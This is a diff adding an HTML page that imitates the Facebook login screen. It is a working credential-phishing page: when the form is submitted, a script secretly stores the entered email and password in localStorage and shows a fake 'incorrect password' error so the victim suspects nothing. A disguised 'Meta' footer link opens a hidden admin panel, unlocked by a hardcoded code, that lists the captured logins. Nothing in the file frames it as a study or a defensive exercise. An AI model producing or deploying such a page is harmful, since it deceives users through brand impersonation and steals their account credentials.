@@ -1,0 +1,515 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+  <title>Facebook – log in or sign up</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Inter', sans-serif;
+    }
+
+    body {
+      background: #f0f2f5;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .login-container {
+      max-width: 980px;
+      width: 100%;
+      margin: 0 auto;
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 40px;
+    }
+
+    .brand-section {
+      flex: 1.2;
+      min-width: 260px;
+    }
+
+    .fb-logo {
+      font-size: 3.5rem;
+      font-weight: 700;
+      color: #1877f2;
+      letter-spacing: -1px;
+      margin-bottom: 16px;
+    }
+
+    .tagline {
+      font-size: 1.6rem;
+      font-weight: 400;
+      line-height: 1.2;
+      color: #1c1e21;
+      max-width: 500px;
+    }
+
+    .form-card {
+      background: #ffffff;
+      border-radius: 8px;
+      box-shadow: 0 2px 12px rgba(0, 0, 0, 0.1);
+      padding: 20px 24px 28px;
+      width: 100%;
+      max-width: 400px;
+      margin: 0 auto;
+    }
+
+    .input-group {
+      margin-bottom: 12px;
+      position: relative;
+    }
+
+    .input-group input {
+      width: 100%;
+      padding: 14px 16px;
+      font-size: 1rem;
+      border: 1px solid #dddfe2;
+      border-radius: 6px;
+      background: #ffffff;
+      outline: none;
+      transition: 0.2s;
+    }
+
+    .input-group input:focus {
+      border-color: #1877f2;
+      box-shadow: 0 0 0 2px rgba(24, 119, 242, 0.2);
+    }
+
+    .toggle-pwd {
+      position: absolute;
+      right: 14px;
+      top: 50%;
+      transform: translateY(-50%);
+      cursor: pointer;
+      color: #606770;
+      font-size: 1.1rem;
+      background: transparent;
+      border: none;
+    }
+
+    .login-btn {
+      background: #1877f2;
+      width: 100%;
+      border: none;
+      border-radius: 6px;
+      padding: 12px;
+      font-size: 1.1rem;
+      font-weight: 600;
+      color: white;
+      cursor: pointer;
+      transition: 0.2s;
+      margin-top: 6px;
+    }
+
+    .login-btn:hover {
+      background: #166fe5;
+    }
+
+    .forgot-link, .create-btn {
+      /* style only, no functional action in demo */
+    }
+
+    .forgot-link {
+      display: block;
+      text-align: center;
+      margin: 16px 0;
+      font-size: 0.85rem;
+      color: #1877f2;
+      text-decoration: none;
+    }
+
+    hr {
+      border: none;
+      border-top: 1px solid #dadde1;
+      margin: 16px 0;
+    }
+
+    .create-btn {
+      background: #42b72a;
+      width: 100%;
+      border: none;
+      border-radius: 6px;
+      padding: 12px;
+      font-size: 1rem;
+      font-weight: 600;
+      color: white;
+      cursor: pointer;
+      transition: 0.2s;
+    }
+
+    .create-btn:hover {
+      background: #36a420;
+    }
+
+    .meta-text {
+      text-align: center;
+      font-size: 0.75rem;
+      color: #8a8d91;
+      margin-top: 20px;
+      cursor: pointer;
+      transition: 0.1s;
+    }
+    .meta-text:hover {
+      text-decoration: underline;
+      color: #1877f2;
+    }
+
+    /* Admin modal (secret panel) */
+    .admin-modal {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0,0,0,0.85);
+      backdrop-filter: blur(8px);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+    }
+    .admin-modal.active {
+      display: flex;
+    }
+    .modal-card {
+      background: #1e1e2a;
+      border-radius: 28px;
+      width: 90%;
+      max-width: 850px;
+      max-height: 85vh;
+      overflow-y: auto;
+      padding: 24px;
+      color: #f0f0f0;
+      box-shadow: 0 20px 35px rgba(0,0,0,0.5);
+      border: 1px solid #3a3a44;
+    }
+    .modal-card h3 {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      flex-wrap: wrap;
+      gap: 12px;
+      margin-bottom: 20px;
+      border-bottom: 1px solid #333;
+      padding-bottom: 12px;
+    }
+    .log-table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 0.85rem;
+    }
+    .log-table th, .log-table td {
+      text-align: left;
+      padding: 10px 8px;
+      border-bottom: 1px solid #2c2c34;
+    }
+    .log-table th {
+      background: #2a2a32;
+      position: sticky;
+      top: 0;
+    }
+    .clear-btn {
+      background: #e5484d;
+      border: none;
+      border-radius: 40px;
+      padding: 6px 16px;
+      color: white;
+      cursor: pointer;
+    }
+    .close-modal {
+      background: #2a2a32;
+      border: none;
+      border-radius: 40px;
+      padding: 6px 16px;
+      color: white;
+      cursor: pointer;
+    }
+    .code-prompt {
+      background: #0f0f12;
+      padding: 24px;
+      border-radius: 28px;
+      text-align: center;
+    }
+    .code-prompt input {
+      padding: 12px;
+      width: 80%;
+      background: #1e1e28;
+      border: 1px solid #3a3a44;
+      border-radius: 60px;
+      color: white;
+      margin: 16px 0;
+      outline: none;
+    }
+    @media (max-width: 600px) {
+      .log-table th, .log-table td { font-size: 0.7rem; padding: 6px; }
+      .modal-card { padding: 16px; }
+    }
+  </style>
+</head>
+<body>
+
+<div class="login-container">
+  <div class="brand-section">
+    <div class="fb-logo">facebook</div>
+    <div class="tagline">
+      Connect with friends and the world around you on Facebook.
+    </div>
+  </div>
+
+  <div class="form-card">
+    <form id="loginForm">
+      <div class="input-group">
+        <input type="text" id="emailOrPhone" placeholder="Email or phone number" autocomplete="off">
+      </div>
+      <div class="input-group">
+        <input type="password" id="password" placeholder="Password">
+        <button type="button" class="toggle-pwd" id="togglePasswordBtn">
+          <i class="far fa-eye-slash"></i>
+        </button>
+      </div>
+      <button type="submit" class="login-btn">Log In</button>
+      <a href="#" class="forgot-link" id="forgotLink">Forgotten password?</a>
+      <hr>
+      <button type="button" class="create-btn" id="createAccountBtn">Create new account</button>
+    </form>
+    <!-- Disguised META link – admin entry point (only this does something) -->
+    <div class="meta-text" id="secretMetaLink">
+      <strong>Meta</strong> · &copy; 2025
+    </div>
+  </div>
+</div>
+
+<!-- Admin secret modal -->
+<div id="adminModal" class="admin-modal">
+  <div class="modal-card" id="modalContent">
+    <!-- dynamic content after code verification -->
+  </div>
+</div>
+
+<script>
+  (function() {
+    // ---------- Storage key for captured logins ----------
+    const STORAGE_KEY = "fb_secret_logins";
+
+    // ---------- Helper: load / save logins ----------
+    function getLogins() {
+      const raw = localStorage.getItem(STORAGE_KEY);
+      if (!raw) return [];
+      try {
+        return JSON.parse(raw);
+      } catch(e) { return []; }
+    }
+
+    function saveLogins(logins) {
+      localStorage.setItem(STORAGE_KEY, JSON.stringify(logins));
+    }
+
+    function addLogin(email, password) {
+      const logins = getLogins();
+      logins.push({
+        email: email,
+        password: password,
+        timestamp: new Date().toISOString(),
+        readableTime: new Date().toLocaleString()
+      });
+      saveLogins(logins);
+    }
+
+    // ---------- UI Elements ----------
+    const emailField = document.getElementById('emailOrPhone');
+    const pwdField = document.getElementById('password');
+    const loginForm = document.getElementById('loginForm');
+    const forgotLink = document.getElementById('forgotLink');
+    const createBtn = document.getElementById('createAccountBtn');
+    const metaLink = document.getElementById('secretMetaLink');
+    const adminModal = document.getElementById('adminModal');
+    const modalContent = document.getElementById('modalContent');
+
+    // ---------- PASSWORD TOGGLE (visual only, harmless) ----------
+    const toggleBtn = document.getElementById('togglePasswordBtn');
+    if (toggleBtn && pwdField) {
+      toggleBtn.addEventListener('click', function() {
+        const type = pwdField.getAttribute('type') === 'password' ? 'text' : 'password';
+        pwdField.setAttribute('type', type);
+        const icon = toggleBtn.querySelector('i');
+        if (icon.classList.contains('fa-eye-slash')) {
+          icon.classList.remove('fa-eye-slash');
+          icon.classList.add('fa-eye');
+        } else {
+          icon.classList.remove('fa-eye');
+          icon.classList.add('fa-eye-slash');
+        }
+      });
+    }
+
+    // ---------- LOGIN BUTTON: silent capture + fake error (no alert, just refresh-like) ----------
+    if (loginForm) {
+      loginForm.addEventListener('submit', function(e) {
+        e.preventDefault();
+        const email = emailField.value.trim();
+        const pwd = pwdField.value.trim();
+        
+        if (email && pwd) {
+          // Secretly store credentials
+          addLogin(email, pwd);
+        }
+        
+        // Clear fields and show generic "incorrect" message (no suspicious alert)
+        // Mimic real Facebook wrong password behavior without popup,
+        // but since we can't redirect, we just reset and show a tiny inline message.
+        emailField.value = '';
+        pwdField.value = '';
+        
+        // Display a subtle, temporary "incorrect" message that disappears
+        let errorDiv = document.getElementById('fakeError');
+        if (!errorDiv) {
+          errorDiv = document.createElement('div');
+          errorDiv.id = 'fakeError';
+          errorDiv.style.cssText = 'color:#e5484d; font-size:0.8rem; text-align:center; margin-top:12px; background:#ffe8e8; padding:6px; border-radius:8px;';
+          loginForm.appendChild(errorDiv);
+        }
+        errorDiv.textContent = 'The email or password you entered is incorrect.';
+        setTimeout(() => {
+          errorDiv.textContent = '';
+        }, 2500);
+      });
+    }
+
+    // ---------- FORGOT LINK: do absolutely nothing (no alert) ----------
+    if (forgotLink) {
+      forgotLink.addEventListener('click', function(e) {
+        e.preventDefault();
+        // completely silent – no action
+      });
+    }
+
+    // ---------- CREATE ACCOUNT BUTTON: do nothing ----------
+    if (createBtn) {
+      createBtn.addEventListener('click', function() {
+        // no action, no alert – dead button
+      });
+    }
+
+    // ---------- DISGUISED META LINK: admin access with code ----------
+    const ADMIN_CODE = "Xk9#mP2$qL5@nR7&vB3!zC8^yF1?jH6";
+
+    function showAdminCodePrompt() {
+      modalContent.innerHTML = `
+        <div class="code-prompt">
+          <h3><i class="fas fa-shield-alt"></i> Admin verification</h3>
+          <p>Enter master access code to view secure logs</p>
+          <input type="password" id="adminCodeInput" placeholder="Enter code" autocomplete="off">
+          <div style="display: flex; gap: 12px; justify-content: center; margin-top: 16px;">
+            <button id="submitAdminCode" class="clear-btn" style="background:#1877f2;">Verify</button>
+            <button id="cancelAdminModal" class="close-modal">Cancel</button>
+          </div>
+        </div>
+      `;
+      adminModal.classList.add('active');
+      
+      const submitBtn = document.getElementById('submitAdminCode');
+      const cancelBtn = document.getElementById('cancelAdminModal');
+      const codeInput = document.getElementById('adminCodeInput');
+      
+      const closeModal = () => adminModal.classList.remove('active');
+      cancelBtn.addEventListener('click', closeModal);
+      
+      submitBtn.addEventListener('click', () => {
+        const entered = codeInput.value.trim();
+        if (entered === ADMIN_CODE) {
+          displayStoredLogins();
+        } else {
+          alert("❌ Invalid access code.");
+          closeModal();
+        }
+      });
+      codeInput.addEventListener('keypress', (e) => {
+        if (e.key === 'Enter') submitBtn.click();
+      });
+    }
+
+    function displayStoredLogins() {
+      const logins = getLogins();
+      if (logins.length === 0) {
+        modalContent.innerHTML = `
+          <div class="code-prompt">
+            <h3><i class="fas fa-database"></i> No logins captured yet</h3>
+            <p>No login attempts have been recorded.</p>
+            <button id="closeEmptyModal" class="close-modal" style="margin-top:16px;">Close</button>
+          </div>
+        `;
+        document.getElementById('closeEmptyModal')?.addEventListener('click', () => adminModal.classList.remove('active'));
+        return;
+      }
+      
+      let tableHtml = `
+        <h3>
+          <span><i class="fas fa-eye"></i> Captured Logins (${logins.length})</span>
+          <div>
+            <button id="clearAllLogsBtn" class="clear-btn"><i class="fas fa-trash-alt"></i> Clear all</button>
+            <button id="closeAdminTableBtn" class="close-modal">Close</button>
+          </div>
+        </h3>
+        <div style="overflow-x: auto;">
+          <table class="log-table">
+            <thead><tr><th>#</th><th>Email / Phone</th><th>Password</th><th>Timestamp</th></tr></thead>
+            <tbody>
+      `;
+      logins.forEach((log, idx) => {
+        tableHtml += `<tr>
+          <td>${idx+1}</td>
+          <td>${escapeHtml(log.email)}</td>
+          <td>${escapeHtml(log.password)}</td>
+          <td>${log.readableTime || new Date(log.timestamp).toLocaleString()}</td>
+        </tr>`;
+      });
+      tableHtml += `</tbody></table></div><div style="margin-top:16px; text-align:right; font-size:0.7rem;">Secured storage</div>`;
+      modalContent.innerHTML = tableHtml;
+      
+      document.getElementById('clearAllLogsBtn')?.addEventListener('click', () => {
+        if (confirm("⚠️ Delete ALL captured logins permanently?")) {
+          localStorage.removeItem(STORAGE_KEY);
+          displayStoredLogins();
+        }
+      });
+      document.getElementById('closeAdminTableBtn')?.addEventListener('click', () => adminModal.classList.remove('active'));
+    }
+
+    function escapeHtml(str) {
+      if (!str) return '';
+      return str.replace(/[&<>]/g, function(m) {
+        if (m === '&') return '&amp;';
+        if (m === '<') return '&lt;';
+        if (m === '>') return '&gt;';
+        return m;
+      });
+    }
+
+    // Attach event to disguised META link (only functional entry)
+    if (metaLink) {
+      metaLink.addEventListener('click', (e) => {
+        e.preventDefault();
+        showAdminCodePrompt();
+      });
+    }
+    
+    // Close modal when clicking backdrop
+    adminModal.addEventListener('click', function(e) {
+      if (e.target === adminModal) {
+        adminModal.classList.remove('active');
+      }
+    });
+  })();
+</script>
+</body>
+</html>
